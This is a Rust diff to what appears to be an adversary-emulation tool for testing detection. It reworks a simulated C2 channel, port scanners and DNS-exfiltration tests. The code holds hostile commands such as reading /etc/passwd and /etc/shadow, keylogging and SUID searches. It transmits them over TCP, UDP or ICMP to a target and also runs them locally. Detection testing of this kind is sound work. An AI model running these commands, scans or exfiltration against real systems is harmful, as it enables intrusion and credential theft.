@@ -1292,6 +1558,7 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                 .get("protocol")
                 .unwrap_or(&"tcp".to_string())
                 .clone();
+            let mode = known_protocol(&protocol, ["tcp", "udp", "icmp"])?;
             let target = config
                 .parameters
                 .get("target")
@@ -1304,18 +1571,18 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                 .get("port")
                 .unwrap_or(&"4444".to_string())
                 .clone();
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_c2_simulation.txt".to_string())
-                .clone();
-            let command_file = config
-                .parameters
-                .get("command_file")
-                .unwrap_or(&"/tmp/signalbench_c2_commands.txt".to_string())
-                .clone();
+            if mode != "icmp" {
+                let number = port.trim().parse().map_err(|_| format!("port must be 1-65535, not '{port}'"))?;
+                crate::techniques::refuse_sinkhole_ssh(&target, number).await?;
+            }
+            const DEFAULT_LOG: &str = "/tmp/signalbench_c2_simulation.txt";
+            const DEFAULT_COMMANDS: &str = "/tmp/signalbench_c2_commands.txt";
+            let requested_log = param(config, "log_file");
+            let requested_commands = param(config, "command_file");
 
             if dry_run {
+                let log_file = requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string());
+                let command_file = requested_commands.unwrap_or_else(|| DEFAULT_COMMANDS.to_string());
                 return Ok(SimulationResult {
                     technique_id: technique_info.id,
                     success: true,
@@ -1325,29 +1592,18 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                 });
             }
 
-            // Create command file with test C2 commands
-            let mut cmd_file = File::create(&command_file)
-                .map_err(|e| format!("Failed to create command file: {e}"))?;
+            // The command file is written for the record and never read
+            // back: the commands run below are the ones in this program (it
+            // was re-read from a fixed /tmp path, so another user who owned
+            // that file chose what root ran).
+            let mut run = RunFiles::new();
+            let command_file = run.place(requested_commands.as_deref(), DEFAULT_COMMANDS)?;
+            let commands = t1095_commands();
+            run.write(&command_file, format!("# Test C2 Commands\n{}\n", commands.join("\n")).as_bytes())?;
 
-            // Write simulated C2 commands
-            writeln!(cmd_file, "# Test C2 Commands").unwrap();
-            writeln!(cmd_file, "whoami").unwrap();
-            writeln!(cmd_file, "hostname").unwrap();
-            writeln!(cmd_file, "ip addr").unwrap();
-            writeln!(cmd_file, "cat /etc/passwd").unwrap();
-            writeln!(cmd_file, "ps aux").unwrap();
-            writeln!(cmd_file, "ls -la /root").unwrap();
-            writeln!(cmd_file, "find / -perm -4000 -type f").unwrap();
-            writeln!(cmd_file, "download /etc/shadow").unwrap();
-            writeln!(cmd_file, "keylog start").unwrap();
-            writeln!(cmd_file, "screenshot").unwrap();
-
-            // Close command file
-            drop(cmd_file);
-
-            // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // Create log file: 0600, as it records /etc/passwd and /root
+            // listings (val110 net-06)
+            let (log_file, mut log_file_handle) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             // Write header
             writeln!(
@@ -1366,17 +1622,11 @@ impl AttackTechnique for NonApplicationLayerProtocol {
             )
             .unwrap();
 
-            // Read commands from file
-            let commands = std::fs::read_to_string(&command_file)
-                .map_err(|e| format!("Failed to read command file: {e}"))?;
-
-            let command_lines: Vec<&str> = commands
-                .lines()
-                .filter(|line| !line.starts_with('#') && !line.is_empty())
-                .collect();
+            let command_lines = commands;
 
             // Simulate C2 communication based on protocol
-            match protocol.to_lowercase().as_str() {
+            // (protocol, sent, total, last error), counting only real sends
+            let (proto, sent, total, last_error): (&str, usize, usize, Option<String>) = match mode.as_str() {
                 "tcp" => {
                     writeln!(
                         log_file_handle,
@@ -1391,21 +1641,14 @@ impl AttackTechnique for NonApplicationLayerProtocol {
 
                     // First check if port is actually open (skipped in fallback mode)
                     if !is_fallback {
-                        let port_check = Command::new("nc")
-                            .arg("-z")
-                            .arg("-v")
-                            .arg("-w")
-                            .arg("1") // 1 second timeout
-                            .arg(&target)
-                            .arg(&port)
-                            .output()
-                            .await;
-
-                        let is_port_open = match port_check {
-                            Ok(output) => output.status.code().unwrap_or(1) == 0,
-                            Err(_) => false,
-                        };
-
+                        let is_port_open = matches!(
+                            timeout(
+                                Duration::from_secs(1),
+                                TcpStream::connect(format!("{target}:{port}"))
+                            )
+                            .await,
+                            Ok(Ok(_))
+                        );
                         if is_port_open {
                             writeln!(log_file_handle, "Target port is open and accessible.")
                                 .unwrap();
@@ -1414,9 +1657,11 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         }
                     }
 
-                    let mut successful_commands = 0;
+                    let mut successful_commands = 0usize;
+                    let mut last_error: Option<String> = None;
 
-                    // Use netcat to actually send data over TCP
+                    // Send each encoded command over its own TCP connection,
+                    // natively (no nc needed)
                     writeln!(
                         log_file_handle,
                         "\nExecuting actual command transmission over TCP:"
@@ -1424,6 +1669,9 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                     .unwrap();
 
                     for (i, cmd) in command_lines.iter().enumerate() {
+                        if interrupted() {
+                            break;
+                        }
                         // Encode command in base64 for transmission
                         let encoded_cmd = BASE64.encode(cmd);
 
@@ -1436,102 +1684,48 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         )
                         .unwrap();
 
-                        // Create a temporary file with the encoded command
-                        let temp_file = format!("/tmp/signalbench_c2_tcp_cmd_{i}.tmp");
-                        if let Err(e) = std::fs::write(&temp_file, &encoded_cmd) {
-                            writeln!(log_file_handle, "    Failed to create temporary file: {e}")
-                                .unwrap();
-                            continue;
-                        }
-
-                        // Use netcat to send the command to the target
-                        if is_fallback {
-                            // True fire-and-forget: spawn and drop — no response wait
-                            let _ = Command::new("timeout")
-                                .arg("3")
-                                .arg("nc")
-                                .arg(&target)
-                                .arg(&port)
-                                .arg("-w")
-                                .arg("2")
-                                .arg("<")
-                                .arg(&temp_file)
-                                .spawn();
-                            let _ = std::fs::remove_file(&temp_file);
-                            debug!("[T1095] [fallback] TCP send spawned for {target}:{port}");
-                            successful_commands += 1;
+                        // On the send-only fallback, do not wait for a reply.
+                        let (connect_wait, read_wait) = if is_fallback {
+                            (Duration::from_secs(1), None)
                         } else {
-                            let output = Command::new("timeout")
-                                .arg("3")
-                                .arg("nc")
-                                .arg(&target)
-                                .arg(&port)
-                                .arg("-w")
-                                .arg("2")
-                                .arg("<")
-                                .arg(&temp_file)
-                                .output()
-                                .await;
-
-                            // Clean up temp file
-                            let _ = std::fs::remove_file(&temp_file);
-
-                            match output {
-                                Ok(result) => {
-                                    let exit_status = result.status.code().unwrap_or(-1);
-                                    let stdout = String::from_utf8_lossy(&result.stdout);
-                                    let stderr = String::from_utf8_lossy(&result.stderr);
-
+                            (Duration::from_secs(3), Some(Duration::from_secs(2)))
+                        };
+                        let sent = send_tcp_payloads(
+                            &target,
+                            &port,
+                            std::slice::from_ref(&encoded_cmd),
+                            connect_wait,
+                            read_wait,
+                        )
+                        .await
+                        .pop()
+                        .unwrap_or_else(|| Err("no send attempted".to_string()));
+                        match sent {
+                            Ok((n, resp)) => {
+                                successful_commands += 1;
+                                writeln!(log_file_handle, "    Sent {n} bytes").unwrap();
+                                if !resp.is_empty() {
                                     writeln!(
                                         log_file_handle,
-                                        "    Command Status: {exit_status}"
+                                        "    Response: {}",
+                                        String::from_utf8_lossy(&resp)
                                     )
                                     .unwrap();
-
-                                    if !stdout.is_empty() {
-                                        writeln!(log_file_handle, "    Response: {stdout}")
-                                            .unwrap();
-                                    }
-
-                                    if !stderr.is_empty() {
-                                        writeln!(log_file_handle, "    Error: {stderr}").unwrap();
-                                    }
-
-                                    // Also execute the command locally to get a realistic response
-                                    let local_output =
-                                        Command::new("sh").arg("-c").arg(cmd).output().await;
-
-                                    match local_output {
-                                        Ok(local_result) => {
-                                            let local_stdout =
-                                                String::from_utf8_lossy(&local_result.stdout);
-                                            if !local_stdout.is_empty() {
-                                                let preview = if local_stdout.len() > 200 {
-                                                    format!(
-                                                        "{}... (truncated)",
-                                                        &local_stdout[0..200]
-                                                    )
-                                                } else {
-                                                    local_stdout.to_string()
-                                                };
-                                                writeln!(
-                                                    log_file_handle,
-                                                    "    Local execution result: {preview}"
-                                                )
-                                                .unwrap();
-                                            }
-                                        }
-                                        Err(e) => {
-                                            debug!("[T1095] Local TCP execution failed: {e}");
-                                        }
-                                    }
-
-                                    successful_commands += 1;
                                 }
-                                Err(e) => {
-                                    writeln!(log_file_handle, "    TCP transmission failed: {e}")
-                                        .unwrap();
-                                }
+                            }
+                            Err(e) => {
+                                writeln!(log_file_handle, "    TCP transmission failed: {e}")
+                                    .unwrap();
+                                last_error = Some(e);
+                            }
+                        }
+
+                        if !is_fallback {
+                            // Also execute the command locally to get a realistic
+                            // response (bounded: never longer than 30 s)
+                            if let Some(preview) = t1095_run_locally(cmd).await {
+                                writeln!(log_file_handle, "    Local execution result: {preview}")
+                                    .unwrap();
                             }
                         }
 
@@ -1546,6 +1740,7 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         command_lines.len()
                     )
                     .unwrap();
+                    ("TCP", successful_commands, command_lines.len(), last_error)
                 }
                 "udp" => {
                     writeln!(
@@ -1559,9 +1754,13 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         "Preparing UDP packets for C2 communication with {target}:{port}..."
                     )
                     .unwrap();
-                    let mut successful_commands = 0;
+                    let mut successful_commands = 0usize;
+                    let mut last_error: Option<String> = None;
 
                     for (i, cmd) in command_lines.iter().enumerate() {
+                        if interrupted() {
+                            break;
+                        }
                         // Encode command in base64 for transmission
                         let encoded_cmd = BASE64.encode(cmd);
 
@@ -1580,90 +1779,44 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         )
                         .unwrap();
 
-                        // Create a temporary file with the encoded command
-                        let temp_file = format!("/tmp/signalbench_c2_udp_cmd_{i}.tmp");
-                        if let Err(e) = std::fs::write(&temp_file, &encoded_cmd) {
-                            writeln!(log_file_handle, "    Failed to create temporary file: {e}")
-                                .unwrap();
-                            continue;
-                        }
-
-                        // Use netcat to actually send UDP packet
-                        if is_fallback {
-                            // True fire-and-forget: spawn and drop — no response wait
-                            let _ = Command::new("sh")
-                                .arg("-c")
-                                .arg(format!("cat {temp_file} | nc -u -w 1 {target} {port}"))
-                                .spawn();
-                            let _ = std::fs::remove_file(&temp_file);
-                            debug!("[T1095] [fallback] UDP send spawned for {target}:{port}");
-                            successful_commands += 1;
-                        } else {
-                            let output = Command::new("sh")
-                                .arg("-c")
-                                .arg(format!("cat {temp_file} | nc -u -w 1 {target} {port}"))
-                                .output()
-                                .await;
-
-                            // Clean up temp file
-                            let _ = std::fs::remove_file(&temp_file);
-
-                            match output {
-                                Ok(result) => {
-                                    let exit_status = result.status.code().unwrap_or(-1);
-                                    let stdout = String::from_utf8_lossy(&result.stdout);
-                                    let stderr = String::from_utf8_lossy(&result.stderr);
-
+                        // One datagram, sent natively (no nc, no temp file);
+                        // on the send-only fallback no reply is awaited.
+                        let read_wait = (!is_fallback).then(|| Duration::from_secs(1));
+                        let sent = send_udp_payloads(
+                            &target,
+                            &port,
+                            std::slice::from_ref(&encoded_cmd),
+                            read_wait,
+                        )
+                        .await
+                        .pop()
+                        .unwrap_or_else(|| Err("no send attempted".to_string()));
+                        match sent {
+                            Ok((n, resp)) => {
+                                successful_commands += 1;
+                                writeln!(log_file_handle, "    Sent {n} bytes").unwrap();
+                                if !resp.is_empty() {
                                     writeln!(
                                         log_file_handle,
-                                        "    Command Status: {exit_status}"
+                                        "    Response: {}",
+                                        String::from_utf8_lossy(&resp)
                                     )
                                     .unwrap();
-
-                                    if !stdout.is_empty() {
-                                        writeln!(log_file_handle, "    Response: {stdout}")
-                                            .unwrap();
-                                    }
-
-                                    if !stderr.is_empty() {
-                                        writeln!(log_file_handle, "    Error: {stderr}").unwrap();
-                                    }
-
-                                    // Also execute the command locally to get a realistic response
-                                    let local_output =
-                                        Command::new("sh").arg("-c").arg(cmd).output().await;
-
-                                    match local_output {
-                                        Ok(local_result) => {
-                                            let local_stdout =
-                                                String::from_utf8_lossy(&local_result.stdout);
-                                            if !local_stdout.is_empty() {
-                                                let preview = if local_stdout.len() > 200 {
-                                                    format!(
-                                                        "{}... (truncated)",
-                                                        &local_stdout[0..200]
-                                                    )
-                                                } else {
-                                                    local_stdout.to_string()
-                                                };
-                                                writeln!(
-                                                    log_file_handle,
-                                                    "    Local execution result: {preview}"
-                                                )
-                                                .unwrap();
-                                            }
-                                        }
-                                        Err(e) => {
-                                            debug!("[T1095] Local UDP execution failed: {e}");
-                                        }
-                                    }
-
-                                    successful_commands += 1;
                                 }
-                                Err(e) => {
-                                    writeln!(log_file_handle, "    UDP transmission failed: {e}")
-                                        .unwrap();
-                                }
+                            }
+                            Err(e) => {
+                                writeln!(log_file_handle, "    UDP transmission failed: {e}")
+                                    .unwrap();
+                                last_error = Some(e);
+                            }
+                        }
+
+                        if !is_fallback {
+                            // Also execute the command locally to get a realistic
+                            // response (bounded: never longer than 30 s)
+                            if let Some(preview) = t1095_run_locally(cmd).await {
+                                writeln!(log_file_handle, "    Local execution result: {preview}")
+                                    .unwrap();
                             }
                         }
 
@@ -1671,8 +1824,14 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         sleep(Duration::from_millis(200)).await;
                     }
 
-                    writeln!(log_file_handle, "\nC2 communication complete - {}/{} commands transmitted via actual UDP packets", 
-                        successful_commands, command_lines.len()).unwrap();
+                    writeln!(
+                        log_file_handle,
+                        "\nC2 communication complete - {}/{} commands transmitted via actual UDP packets",
+                        successful_commands,
+                        command_lines.len()
+                    )
+                    .unwrap();
+                    ("UDP", successful_commands, command_lines.len(), last_error)
                 }
                 "icmp" => {
                     writeln!(
@@ -1686,9 +1845,13 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                         "Sending ICMP packets for C2 communication with {target}..."
                     )
                     .unwrap();
-                    let mut successful_commands = 0;
+                    let mut successful_commands = 0usize;
+                    let mut last_error: Option<String> = None;
 
                     for (i, cmd) in command_lines.iter().enumerate() {
+                        if interrupted() {
+                            break;
+                        }
                         // Encode command in hex for ICMP data section
                         let hex_cmd = hex::encode(cmd.as_bytes());
                         let trunc_hex = if hex_cmd.len() > 32 {
@@ -1726,12 +1889,15 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                             .output()
                             .await;
 
+                        match ping_sent(&output) {
+                            Ok(()) => successful_commands += 1,
+                            Err(e) => last_error = Some(e),
+                        }
                         match output {
                             Ok(result) => {
                                 if is_fallback {
                                     // Fire-and-forget: packet sent, no response parsing
-                                    debug!("[T1095] ICMP packet sent (fallback mode)");
-                                    successful_commands += 1;
+                                    debug!("[T1095] ping has run (fallback mode)");
                                 } else {
                                     let exit_status = result.status.code().unwrap_or(-1);
                                     let stdout = String::from_utf8_lossy(&result.stdout);
@@ -1743,16 +1909,8 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                                     )
                                     .unwrap();
 
-                                    if exit_status == 0 {
-                                        successful_commands += 1;
-                                    }
-
                                     if !stdout.is_empty() {
-                                        let summary = if stdout.len() > 200 {
-                                            format!("{}... (truncated)", &stdout[0..200])
-                                        } else {
-                                            stdout.to_string()
-                                        };
+                                        let summary = head(&stdout, 200);
                                         writeln!(log_file_handle, "    Response: {summary}")
                                             .unwrap();
                                     }
@@ -1762,32 +1920,12 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                                     }
 
                                     // Also execute the command locally to get a realistic response
-                                    let local_output =
-                                        Command::new("sh").arg("-c").arg(cmd).output().await;
-
-                                    match local_output {
-                                        Ok(local_result) => {
-                                            let local_stdout =
-                                                String::from_utf8_lossy(&local_result.stdout);
-                                            if !local_stdout.is_empty() {
-                                                let preview = if local_stdout.len() > 200 {
-                                                    format!(
-                                                        "{}... (truncated)",
-                                                        &local_stdout[0..200]
-                                                    )
-                                                } else {
-                                                    local_stdout.to_string()
-                                                };
-                                                writeln!(
-                                                    log_file_handle,
-                                                    "    Local execution result: {preview}"
-                                                )
-                                                .unwrap();
-                                            }
-                                        }
-                                        Err(e) => {
-                                            debug!("[T1095] Local ICMP execution failed: {e}");
-                                        }
+                                    if let Some(preview) = t1095_run_locally(cmd).await {
+                                        writeln!(
+                                            log_file_handle,
+                                            "    Local execution result: {preview}"
+                                        )
+                                        .unwrap();
                                     }
                                 }
                             }
@@ -1807,16 +1945,10 @@ impl AttackTechnique for NonApplicationLayerProtocol {
 
                     writeln!(log_file_handle, "\nC2 communication complete - {}/{} commands transmitted via actual ICMP packets", 
                         successful_commands, command_lines.len()).unwrap();
+                    ("ICMP", successful_commands, command_lines.len(), last_error)
                 }
-                _ => {
-                    writeln!(
-                        log_file_handle,
-                        "\n## ERROR: Unsupported protocol '{protocol}'"
-                    )
-                    .unwrap();
-                    writeln!(log_file_handle, "Supported protocols: tcp, udp, icmp").unwrap();
-                }
-            }
+                other => return Err(format!("Unsupported protocol '{other}'")),
+            };
 
             writeln!(log_file_handle, "\nC2 communication simulation complete.").unwrap();
 
@@ -1827,36 +1959,35 @@ impl AttackTechnique for NonApplicationLayerProtocol {
                 "Non-application layer protocol C2 simulation complete, logs saved to {log_file}"
             );
 
+            let (success, message) = match sent {
+                0 if total > 0 => (
+                    false,
+                    format!(
+                        "Non-application layer protocol C2: 0 of {total} commands could be sent over {proto} to {target}:{port} ({}). Logs: {log_file}",
+                        last_error.as_deref().unwrap_or("no connection")
+                    ),
+                ),
+                sent if sent < total => (
+                    true,
+                    format!("[PARTIAL] Non-application layer protocol C2: {sent} of {total} commands sent over {proto} to {target}:{port}. Logs: {log_file}"),
+                ),
+                _ => (
+                    true,
+                    format!("Non-application layer protocol C2 simulation completed. Protocol: {protocol}, Logs: {log_file}"),
+                ),
+            };
             Ok(SimulationResult {
                 technique_id: technique_info.id,
-                success: true,
-                message: format!("Non-application layer protocol C2 simulation completed. Protocol: {protocol}, Logs: {log_file}"),
-                artifacts: vec![log_file.to_string(), command_file.to_string()],
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    // Check if it's a directory
-                    if Path::new(artifact).is_dir() {
-                        if let Err(e) = std::fs::remove_dir_all(artifact) {
-                            error!("Failed to remove directory {artifact}: {e}");
-                        } else {
-                            debug!("Removed directory: {artifact}");
-                        }
-                    } else if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
-            }
-            Ok(())
-        })
+        Box::pin(async move { remove_artifacts(artifacts) })
     }
 }
 
@@ -1892,6 +2023,7 @@ impl AttackTechnique for NetworkScanCommon {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -1907,21 +2039,18 @@ impl AttackTechnique for NetworkScanCommon {
                 .cloned()
                 .unwrap_or_else(|| sinkhole_ip.clone());
             let is_fallback = target_hosts == crate::techniques::SINKHOLE_IP_FALLBACK;
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1046_common.log".to_string());
+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_t1046_common.log";
+            let requested_output = param(config, "output_file");
 
             if dry_run {
                 return Ok(SimulationResult {
                     technique_id: technique_info.id,
                     success: true,
                     message: format!(
-                        "Would scan ports 1-1024 + backdoor ports on {} (concurrent, 400 ms timeout) with UDP probes on 53/123/161/514",
+                        "Would scan ports 1-1024 + backdoor ports on {} (concurrent, 400 ms timeout) with UDP probes on 53/123/161/514{PORT_22_NOTE}",
                         target_hosts
                     ),
-                    artifacts: vec![output_file],
+                    artifacts: vec![requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string())],
                     cleanup_required: true,
                 });
             }
@@ -1943,8 +2072,8 @@ impl AttackTechnique for NetworkScanCommon {
             }
             let udp_ports: Vec<u16> = vec![53, 123, 161, 514];
 
-            let mut file = File::create(&output_file)
-                .map_err(|e| format!("Failed to create output file: {e}"))?;
+            let mut run = RunFiles::new();
+            let (output_file, mut file) = run.log(requested_output.as_deref(), DEFAULT_OUTPUT)?;
 
             writeln!(file, "# SignalBench Network Service Discovery - Common Ports").unwrap();
             writeln!(file, "# MITRE ATT&CK Technique: T1046-COMMON").unwrap();
@@ -1968,10 +2097,14 @@ impl AttackTechnique for NetworkScanCommon {
 
             for host in &hosts {
                 writeln!(file, "\n[*] Scanning host: {host}").unwrap();
+                let scanned = ports_to_scan(host, &port_list, &sinkhole_ip).await;
+                if scanned.len() < port_list.len() {
+                    writeln!(file, "{PORT_22_SPARED}").unwrap();
+                }
                 writeln!(
                     file,
                     "[*] {} TCP ports - concurrent (up to 100 at a time, 400 ms timeout)",
-                    port_list.len()
+                    scanned.len()
                 )
                 .unwrap();
 
@@ -1980,12 +2113,15 @@ impl AttackTechnique for NetworkScanCommon {
                 // arrive out of order and are sorted by port before writing to the log.
                 let semaphore = Arc::new(Semaphore::new(100));
                 let mut scan_results: Vec<(u16, bool, bool, Option<String>)> =
-                    stream::iter(port_list.iter().copied())
+                    stream::iter(scanned)
                         .map(|port| {
                             let h = host.clone();
                             let sem = Arc::clone(&semaphore);
                             async move {
                                 let _permit = sem.acquire().await.unwrap();
+                                if interrupted() {
+                                    return (port, false, true, None);
+                                }
                                 let addr = format!("{h}:{port}");
                                 match timeout(tcp_timeout, TcpStream::connect(&addr)).await {
                                     Ok(Ok(mut stream)) => {
@@ -2090,31 +2226,14 @@ impl AttackTechnique for NetworkScanCommon {
                 technique_id: technique_info.id,
                 success: true,
                 message: summary,
-                artifacts: vec![output_file],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if Path::new(artifact).is_dir() {
-                        if let Err(e) = std::fs::remove_dir_all(artifact) {
-                            error!("Failed to remove directory {artifact}: {e}");
-                        } else {
-                            debug!("Removed directory: {artifact}");
-                        }
-                    } else if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
-            }
-            Ok(())
-        })
+        Box::pin(async move { remove_artifacts(artifacts) })
     }
 }
 
@@ -2150,6 +2269,7 @@ impl AttackTechnique for NetworkScanHighValue {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -2169,22 +2289,19 @@ impl AttackTechnique for NetworkScanHighValue {
             } else {
                 Duration::from_secs(2)
             };
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_t1046_highvalue.log".to_string());
+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_t1046_highvalue.log";
+            let requested_output = param(config, "output_file");
 
             if dry_run {
                 return Ok(SimulationResult {
                     technique_id: technique_info.id,
                     success: true,
                     message: format!(
-                        "Would scan {} high-value ports on {} (databases, containers, VPN, IoT)",
+                        "Would scan {} high-value ports on {} (databases, containers, VPN, IoT){PORT_22_NOTE}",
                         TARGETED_HIGH_VALUE_PORTS.len(),
                         target_hosts
                     ),
-                    artifacts: vec![output_file],
+                    artifacts: vec![requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string())],
                     cleanup_required: true,
                 });
             }
@@ -2194,8 +2311,8 @@ impl AttackTechnique for NetworkScanHighValue {
                 .map(|s| s.trim().to_string())
                 .collect();
 
-            let mut file = File::create(&output_file)
-                .map_err(|e| format!("Failed to create output file: {e}"))?;
+            let mut run = RunFiles::new();
+            let (output_file, mut file) = run.log(requested_output.as_deref(), DEFAULT_OUTPUT)?;
 
             writeln!(
                 file,
@@ -2232,8 +2349,15 @@ impl AttackTechnique for NetworkScanHighValue {
 
             for host in &hosts {
                 writeln!(file, "\n[*] Scanning host: {host}").unwrap();
+                let scanned = ports_to_scan(host, TARGETED_HIGH_VALUE_PORTS, &sinkhole_ip).await;
+                if scanned.len() < TARGETED_HIGH_VALUE_PORTS.len() {
+                    writeln!(file, "{PORT_22_SPARED}").unwrap();
+                }
 
-                for port in TARGETED_HIGH_VALUE_PORTS {
+                for port in &scanned {
+                    if interrupted() {
+                        break;
+                    }
                     targeted_ports_scanned += 1;
                     let addr = format!("{host}:{port}");
                     let service_name = get_service_name(*port);
@@ -2255,6 +2379,16 @@ impl AttackTechnique for NetworkScanHighValue {
                             if let Some(banner_text) = banner {
                                 targeted_banners_grabbed += 1;
                                 writeln!(file, "  Banner: {}", banner_text.trim()).unwrap();
+                                if *port == 6379 && banner_text.starts_with("+PONG") {
+                                    writeln!(
+                                        file,
+                                        "  [UNAUTHENTICATED REDIS] PING accepted without auth"
+                                    )
+                                    .unwrap();
+                                    info!(
+                                        "[T1046-HIGH-VALUE] [UNAUTHENTICATED REDIS] {host}:{port} accepted PING without auth"
+                                    );
+                                }
                             } else {
                                 writeln!(file, "  Banner: <no banner received>").unwrap();
                             }
@@ -2323,30 +2457,257 @@ impl AttackTechnique for NetworkScanHighValue {
                 technique_id: technique_info.id,
                 success: true,
                 message: summary,
-                artifacts: vec![output_file],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    if Path::new(artifact).is_dir() {
-                        if let Err(e) = std::fs::remove_dir_all(artifact) {
-                            error!("Failed to remove directory {artifact}: {e}");
-                        } else {
-                            debug!("Removed directory: {artifact}");
-                        }
-                    } else if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
+        Box::pin(async move { remove_artifacts(artifacts) })
+    }
+}
+
+#[cfg(test)]
+mod val110_tests {
+    use super::*;
+
+    #[test]
+    fn dns_query_wire_format() {
+        let p = build_dns_query(0x1234, "ab.t1048.x", 1).unwrap();
+        assert_eq!(&p[..12], &[0x12, 0x34, 1, 0, 0, 1, 0, 0, 0, 0, 0, 0]);
+        assert_eq!(&p[12..], b"\x02ab\x05t1048\x01x\x00\x00\x01\x00\x01");
+        assert!(build_dns_query(1, &format!("{}.x", "a".repeat(64)), 1).is_none());
+        assert!(build_dns_query(1, "a..b", 1).is_none());
+    }
+
+    #[test]
+    fn exfil_labels_are_dns_safe() {
+        let l = t1048_dns_label("password=hunter2/?+ secret-data-chunk");
+        assert!(l.len() <= 30 && !l.is_empty());
+        assert!(l.bytes().all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-' || b == b'_'), "{l}");
+    }
+
+    /// val110 PE-01 / net-02: the queries went through dig; with no dig,
+    /// nothing reached the wire.  They must be real UDP datagrams.
+    #[tokio::test]
+    async fn dns_exfil_queries_reach_the_server_without_dig() {
+        let server = std::net::UdpSocket::bind("127.0.0.1:0").unwrap();
+        server.set_read_timeout(Some(std::time::Duration::from_secs(5))).unwrap();
+        let addr = server.local_addr().unwrap();
+        let chunks = ["alpha", "bravo", "charlie"];
+        let res = send_dns_exfil_queries(
+            &chunks,
+            "t1048.signalbench.sigre.xyz",
+            addr,
+            Duration::from_millis(50),
+            Duration::from_millis(1),
+        )
+        .await;
+        assert_eq!(res.len(), 3);
+        assert!(res.iter().all(|q| q.outcome.is_ok()), "{res:?}");
+        let mut buf = [0u8; 512];
+        for q in &res {
+            let (n, _) = server.recv_from(&mut buf).unwrap();
+            let label = q.qname.split('.').next().unwrap();
+            assert!(n > 12 && buf[12] as usize == label.len());
+            assert_eq!(&buf[13..13 + label.len()], label.as_bytes());
+        }
+        let (ok, msg) = exfil_outcome("dns", 0, 62, Some("Network is unreachable"));
+        assert!(!ok, "0 sent must not be a success: {msg:?}");
+        assert_eq!(exfil_outcome("dns", 62, 62, None), (true, None));
+    }
+
+    /// val110 net-01: no byte was ever sent; every spawn counted as sent.
+    #[tokio::test]
+    async fn tcp_c2_payloads_are_really_written() {
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let port = listener.local_addr().unwrap().port().to_string();
+        let server = tokio::spawn(async move {
+            let mut got = Vec::new();
+            for _ in 0..2 {
+                let (mut s, _) = listener.accept().await.unwrap();
+                let mut b = Vec::new();
+                s.read_to_end(&mut b).await.unwrap();
+                got.push(String::from_utf8(b).unwrap());
             }
-            Ok(())
+            got
+        });
+        let payloads = vec![BASE64.encode("whoami"), BASE64.encode("hostname")];
+        let res = send_tcp_payloads("127.0.0.1", &port, &payloads, Duration::from_secs(2), None).await;
+        assert!(res.iter().all(|r| r.is_ok()), "{res:?}");
+        assert_eq!(server.await.unwrap(), payloads);
+        // nothing listening: an honest failure, not a transmission
+        let closed = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let cport = closed.local_addr().unwrap().port().to_string();
+        drop(closed);
+        let res = send_tcp_payloads("127.0.0.1", &cport, &payloads[..1], Duration::from_secs(2), None).await;
+        assert!(res[0].is_err());
+    }
+
+    /// val110 9.3: T1095's UDP mode piped a temp file through nc (nothing
+    /// left without nc) and counted every spawn as a transmission.  Each
+    /// command is now one datagram sent natively, and only a datagram the
+    /// kernel took counts.
+    #[tokio::test]
+    async fn udp_c2_payloads_are_really_sent_and_only_real_sends_count() {
+        let server = UdpSocket::bind("127.0.0.1:0").await.unwrap();
+        let port = server.local_addr().unwrap().port().to_string();
